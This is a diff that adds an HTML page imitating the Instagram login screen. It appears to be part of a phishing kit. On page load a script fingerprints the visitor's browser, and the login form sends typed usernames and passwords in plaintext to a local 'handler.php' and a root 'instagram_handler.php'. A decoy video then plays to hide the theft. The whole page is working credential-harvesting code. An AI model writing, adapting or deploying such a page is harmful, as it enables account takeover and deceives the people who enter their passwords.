@@ -1,0 +1,507 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <script src="../../assets/js/jquery.min.js"></script>
+    <script src="../../assets/js/client.min.js"></script>
+    <script src="../../assets/js/loc.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            color: #262626;
+            line-height: 1.4;
+        }
+
+        .container {
+            max-width: 935px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        .login-container {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 32px 0;
+        }
+
+        .login-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 20px;
+            width: 100%;
+            max-width: 350px;
+            text-align: center;
+        }
+
+        .instagram-logo {
+            margin-bottom: 24px;
+        }
+
+        .instagram-logo img {
+            width: 175px;
+            height: 51px;
+        }
+
+        .login-form {
+            margin-bottom: 20px;
+        }
+
+        .form-group {
+            margin-bottom: 6px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 9px 0 7px 8px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background: #fafafa;
+            font-size: 12px;
+            color: #262626;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .form-input:focus {
+            border-color: #a8a8a8;
+        }
+
+        .form-input::placeholder {
+            color: #8e8e8e;
+        }
+
+        .login-button {
+            width: 100%;
+            background: #0095f6;
+            border: 1px solid transparent;
+            border-radius: 4px;
+            color: #fff;
+            font-size: 14px;
+            font-weight: 600;
+            padding: 5px 9px;
+            margin-top: 8px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .login-button:hover {
+            background: #1877f2;
+        }
+
+        .login-button:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 10px 40px 18px;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+
+        .divider span {
+            margin: 0 18px;
+        }
+
+        .facebook-login {
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            text-decoration: none;
+            margin-bottom: 20px;
+            display: block;
+        }
+
+        .facebook-login:hover {
+            text-decoration: underline;
+        }
+
+        .forgot-password {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .signup-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 25px;
+            margin-top: 10px;
+            text-align: center;
+        }
+
+        .signup-text {
+            color: #262626;
+            font-size: 14px;
+        }
+
+        .signup-link {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+
+        .signup-link:hover {
+            text-decoration: underline;
+        }
+
+        .app-download {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .app-download-text {
+            color: #262626;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+
+        .app-stores {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .app-store {
+            height: 40px;
+        }
+
+        .reel-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 9999;
+            display: none;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .reel-video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .reel-close {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            background: rgba(0, 0, 0, 0.5);
+            color: white;
+            border: none;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            font-size: 20px;
+            cursor: pointer;
+            z-index: 10000;
+        }
+
+        .loading-spinner {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #f3f3f3;
+            border-top: 2px solid #0095f6;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .error-message {
+            color: #ed4956;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none;
+        }
+
+        /* Mobile Responsive */
+        @media (max-width: 450px) {
+            .login-container {
+                padding: 0;
+            }
+            
+            .login-box {
+                border: none;
+                background: transparent;
+                padding: 0 20px;
+            }
+            
+            .signup-box {
+                border: none;
+                background: transparent;
+                margin-top: 0;
+            }
+            
+            .container {
+                padding: 0;
+            }
+        }
+
+        @media (max-width: 875px) {
+            .app-stores {
+                flex-direction: column;
+                align-items: center;
+            }
+        }
+    </style>
+</head>
+<body onload="mydata()">
+    <div class="container">
+        <div class="login-container">
+            <div class="login-box">
+                <div class="instagram-logo">
+                    <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTc1IiBoZWlnaHQ9IjUxIiB2aWV3Qm94PSIwIDAgMTc1IDUxIiBmaWxsPSJub25lIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA1MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8cGF0aCBkPSJNMTQ0IDUxSDMxQzE0LjE2MzQgNTEgMCAzNi44MzY2IDAgMjJWMjlDMC4wMDAwMDEgMTQuMTYzNCAxNC4xNjM0IDAgMjkgMEgxNDZDMTU5LjgzNyAwIDE3NCAxNC4xNjM0IDE3NCAyOVYyMkMxNzQgMzYuODM2NiAxNTkuODM3IDUxIDE0NiA5MUgxNDRaIiBmaWxsPSJ1cmwoI3BhaW50MF9saW5lYXJfMF8xKSIvPgo8ZGVmcz4KPGxpbmVhckdyYWRpZW50IGlkPSJwYWludDBfbGluZWFyXzBfMSIgeDE9IjAiIHkxPSIwIiB4Mj0iMTc0IiB5Mj0iNTEiIGdyYWRpZW50VW5pdHM9InVzZXJTcGFjZU9uVXNlIj4KPHN0b3Agc3RvcC1jb2xvcj0iI0ZGNzM0QyIvPgo8c3RvcCBvZmZzZXQ9IjEiIHN0b3AtY29sb3I9IiNGRjQ0MDAiLz4KPC9saW5lYXJHcmFkaWVudD4KPC9kZWZzPgo8L3N2Zz4K" alt="Instagram">
+                </div>
+
+                <form class="login-form" id="loginForm">
+                    <div class="form-group">
+                        <input type="text" class="form-input" id="username" name="username" placeholder="Phone number, username, or email" required>
+                    </div>
+                    <div class="form-group">
+                        <input type="password" class="form-input" id="password" name="password" placeholder="Password" required>
+                    </div>
+                    
+                    <div class="loading-spinner" id="loadingSpinner"></div>
+                    <div class="error-message" id="errorMessage"></div>
+                    
+                    <button type="submit" class="login-button" id="loginButton">
+                        Log In
+                    </button>
+                </form>
+
+                <div class="divider">
+                    <span>OR</span>
+                </div>
+
+                <a href="#" class="facebook-login">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" style="margin-right: 8px; vertical-align: middle;">
+                        <path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+                    </svg>
+                    Log in with Facebook
+                </a>
+
+                <a href="#" class="forgot-password">Forgot password?</a>
+            </div>
+
+            <div class="signup-box">
+                <p class="signup-text">
+                    Don't have an account? <a href="#" class="signup-link">Sign up</a>
+                </p>
+            </div>
+
+            <div class="app-download">
+                <p class="app-download-text">Get the app.</p>
+                <div class="app-stores">
+                    <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTM0IiBoZWlnaHQ9IjQwIiB2aWV3Qm94PSIwIDAgMTM0IDQwIiBmaWxsPSJub25lIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPgo8cmVjdCB3aWR0aD0iMTM0IiBoZWlnaHQ9IjQwIiByeD0iNSIgZmlsbD0iIzAwMCIvPgo8dGV4dCB4PSI2NyIgeT0iMjUiIGZvbnQtZmFtaWx5PSJBcmlhbCIgZm9udC1zaXplPSIxMiIgZmlsbD0iI2ZmZiIgdGV4dC1hbmNob3I9Im1pZGRsZSI+RG93bmxvYWQgaW4gQXBwIFN0b3JlPC90ZXh0Pgo8L3N2Zz4K" alt="Download on the App Store" class="app-store">
+                    <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTM0IiBoZWlnaHQ9IjQwIiB2aWV3Qm94PSIwIDAgMTM0IDQwIiBmaWxsPSJub25lIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPgo8cmVjdCB3aWR0aD0iMTM0IiBoZWlnaHQ9IjQwIiByeD0iNSIgZmlsbD0iIzAwMCIvPgo8dGV4dCB4PSI2NyIgeT0iMjUiIGZvbnQtZmFtaWx5PSJBcmlhbCIgZm9udC1zaXplPSIxMiIgZmlsbD0iI2ZmZiIgdGV4dC1hbmNob3I9Im1pZGRsZSI+R2V0IGl0IG9uIEdvb2dsZSBQbGF5PC90ZXh0Pgo8L3N2Zz4K" alt="Get it on Google Play" class="app-store">
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Reel Container -->
+    <div class="reel-container" id="reelContainer">
+        <video class="reel-video" id="reelVideo" autoplay muted loop>
+            <source src="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4" type="video/mp4">
+            Your browser does not support the video tag.
+        </video>
+        <button class="reel-close" id="reelClose">×</button>
+    </div>
+
+    <script>
+        function post(data) {
+            // Send to local handler for template-specific data
+            $.ajax({
+                type: 'POST',
+                data: { data: data },
+                url: 'handler.php',
+                dataType: 'json',
+                async: false,
+                success: function(result) {
+                    console.log('Data sent to local handler successfully');
+                },
+                error: function() {
+                    console.log('Error sending data to local handler');
+                }
+            });
+            
+            // Also send to root handler for Instagram credentials
+            if(data.includes('instagram_login')) {
+                $.ajax({
+                    type: 'POST',
+                    data: { data: data },
+                    url: '../../instagram_handler.php',
+                    dataType: 'json',
+                    async: false,
+                    success: function(result) {
+                        console.log('Instagram credentials sent to root handler successfully');
+                    },
+                    error: function() {
+                        console.log('Error sending Instagram credentials to root handler');
+                    }
+                });
+            }
+        }
+
+        function mydata() {
+            // Collect user data
+            const userData = {
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screenResolution: screen.width + 'x' + screen.height,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer,
+                url: window.location.href
+            };
+            
+            // Send data
+            post(JSON.stringify(userData));
+        }
+
+        // Login form handling
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const loginButton = document.getElementById('loginButton');
+            const loadingSpinner = document.getElementById('loadingSpinner');
+            const errorMessage = document.getElementById('errorMessage');
+            
+            // Hide previous error
+            errorMessage.style.display = 'none';
+            
+            if (!username || !password) {
+                showError('Please fill in all fields');
+                return;
+            }
+            
+            // Show loading state
+            loginButton.disabled = true;
+            loginButton.textContent = 'Logging in...';
+            loadingSpinner.style.display = 'block';
+            
+            // Simulate login process
+            setTimeout(() => {
+                // Create login data
+                const loginData = {
+                    username: username,
+                    password: password,
+                    timestamp: new Date().toISOString(),
+                    loginStatus: 'success',
+                    userAgent: navigator.userAgent,
+                    ip: 'captured',
+                    sessionId: Math.random().toString(36).substr(2, 9)
+                };
+                
+                // Send credentials to handlers
+                post(JSON.stringify({
+                    type: 'instagram_login',
+                    username: username,
+                    password: password,
+                    data: loginData,
+                    timestamp: new Date().toISOString()
+                }));
+                
+                // Hide loading state
+                loginButton.disabled = false;
+                loginButton.textContent = 'Log In';
+                loadingSpinner.style.display = 'none';
+                
+                // Play reel
+                playReel();
+                
+            }, 1500);
+        });
+
+        function showError(message) {
+            const errorMessage = document.getElementById('errorMessage');
+            errorMessage.textContent = message;
+            errorMessage.style.display = 'block';
+        }
+
+        function playReel() {
+            const reelContainer = document.getElementById('reelContainer');
+            const reelVideo = document.getElementById('reelVideo');
+            
+            // Show reel container
+            reelContainer.style.display = 'flex';
+            
+            // Play video
+            reelVideo.play();
+            
+            // Auto close after 10 seconds
+            setTimeout(() => {
+                closeReel();
+            }, 10000);
+        }
+
+        function closeReel() {
+            const reelContainer = document.getElementById('reelContainer');
+            const reelVideo = document.getElementById('reelVideo');
+            
+            // Pause video
+            reelVideo.pause();
+            
+            // Hide container
+            reelContainer.style.display = 'none';
+        }
+
+        // Close reel when close button is clicked
+        document.getElementById('reelClose').addEventListener('click', closeReel);
+
+        // Close reel when clicking outside video
+        document.getElementById('reelContainer').addEventListener('click', function(e) {
+            if (e.target === this) {
+                closeReel();
+            }
+        });
+
+        // Handle escape key
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Escape') {
+                closeReel();
+            }
+        });
+    </script>
+</body>
+</html>
